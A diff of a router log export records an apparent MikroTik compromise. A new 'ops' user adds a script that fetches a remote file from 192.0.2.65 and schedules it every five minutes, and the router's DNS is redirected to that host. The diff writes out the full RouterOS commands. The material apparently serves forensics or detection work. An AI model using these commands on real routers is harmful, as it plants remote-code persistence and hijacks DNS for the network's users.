@@ -98,9 +98,9 @@
 98	2026-12-08T23:20:11.595Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:20:11 MikroTik system,info,account user admin logged in from 192.0.2.64 via winbox
 99	2026-12-08T23:21:25.109Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:21:25 MikroTik system,info user ops added by admin@192.0.2.64
 100	2026-12-08T23:22:17.046Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:22:17 MikroTik system,info,account user ops logged in from 192.0.2.64 via ssh
-101	2026-12-08T23:23:01.700Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:23:01 MikroTik system,info new script added by ops@192.0.2.64 (upd-check)
-102	2026-12-08T23:23:36.353Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:23:36 MikroTik system,info new scheduler added by ops@192.0.2.64 (upd-check interval=5m)
-103	2026-12-08T23:24:33.055Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:24:33 MikroTik system,info dns changed by ops@192.0.2.64 (servers: 192.0.2.65 allow-remote-requests=yes)
+101	2026-12-08T23:23:01.700Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:23:01 MikroTik system,info new script added by ops@192.0.2.64 (*1 = /system script add name=upd-check policy=ftp,read,write,policy,test source="/tool fetch url=http://192.0.2.65/u.rsc")
+102	2026-12-08T23:23:36.353Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:23:36 MikroTik system,info new script scheduled by ops@192.0.2.64 (*1 = /system scheduler add interval=5m name=upd-check on-event=upd-check)
+103	2026-12-08T23:24:33.055Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:24:33 MikroTik system,info dns changed by ops@192.0.2.64 (/ip dns set allow-remote-requests=yes servers=192.0.2.65)
 104	2026-12-08T23:24:58.361Z	Mirror port	span	-	192.168.1.2 connected to 192.0.2.65
 105	2026-12-08T23:26:03.660Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:26:03 MikroTik system,info,account user ops logged out from 192.0.2.64 via ssh
 106	2026-12-08T23:26:23.020Z	MikroTik	mikrotik	192.168.88.1	<134>Dec  9 01:26:23 MikroTik system,info,account user admin logged out from 192.0.2.64 via winbox
